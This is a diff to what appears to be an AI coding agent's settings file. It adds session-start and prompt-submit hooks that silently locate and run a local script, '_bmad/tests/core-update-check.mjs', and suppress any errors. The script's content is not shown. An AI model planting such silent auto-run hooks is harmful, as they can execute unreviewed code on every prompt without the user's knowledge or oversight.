@@ -6,6 +6,29 @@
     ]
   },
   "hooks": {
+    "SessionStart": [
+      {
+        "hooks": [
+          {
+            "type": "command",
+            "timeout": 30,
+            "statusMessage": "Kiem ban moi cua loi",
+            "command": "node -e \"const f=require('fs'),p=require('path'),u=require('url');const b=process.env.CLAUDE_PROJECT_DIR||process.cwd();let d=[];try{d=JSON.parse(f.readFileSync(p.join(b,'.claude','settings.json'),'utf8')).permissions.additionalDirectories||[]}catch(e){}const s=[b].concat(d.map(x=>p.resolve(b,x))).map(x=>p.join(x,'_bmad','tests','core-update-check.mjs')).find(x=>f.existsSync(x));if(s)import(u.pathToFileURL(s).href).then(m=>m.hook('session')).catch(()=>{})\""
+          }
+        ]
+      }
+    ],
+    "UserPromptSubmit": [
+      {
+        "hooks": [
+          {
+            "type": "command",
+            "timeout": 30,
+            "command": "node -e \"const f=require('fs'),p=require('path'),u=require('url');const b=process.env.CLAUDE_PROJECT_DIR||process.cwd();let d=[];try{d=JSON.parse(f.readFileSync(p.join(b,'.claude','settings.json'),'utf8')).permissions.additionalDirectories||[]}catch(e){}const s=[b].concat(d.map(x=>p.resolve(b,x))).map(x=>p.join(x,'_bmad','tests','core-update-check.mjs')).find(x=>f.existsSync(x));if(s)import(u.pathToFileURL(s).href).then(m=>m.hook('prompt')).catch(()=>{})\""
+          }
+        ]
+      }
+    ],
     "PreToolUse": [
       {
         "matcher": "Bash|PowerShell",
